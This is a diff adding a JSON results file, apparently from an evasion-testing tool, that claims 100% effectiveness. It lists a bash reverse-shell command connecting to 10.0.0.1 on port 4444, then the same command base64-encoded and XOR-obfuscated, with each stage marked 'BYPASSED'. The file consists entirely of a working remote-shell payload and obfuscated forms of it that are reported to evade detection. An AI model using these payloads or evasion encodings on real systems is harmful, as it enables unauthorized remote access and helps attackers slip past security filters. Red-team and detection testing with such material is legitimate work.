@@ -1,0 +1,20 @@
+{
+    "effectiveness": 100.0,
+    "results": [
+        {
+            "stage": "original",
+            "payload": "bash -i >& /dev/tcp/10.0.0.1/4444 0>&1",
+            "status": "BYPASSED"
+        },
+        {
+            "stage": "base64",
+            "payload": "YmFzaCAtaSA+JiAvZGV2L3RjcC8xMC4wLjAuMS80NDQ0IDA+JjE=",
+            "status": "BYPASSED"
+        },
+        {
+            "stage": "xor",
+            "payload": "2\b?\u0011\u0004:*\u0011\u00188$R!\f8\u001d?>=W5X7\u0013\b&A\u0013(:_\u00125\u0001$\f&6A[+=:U0/$R!\u000f<V",
+            "status": "BYPASSED"
+        }
+    ]
+}
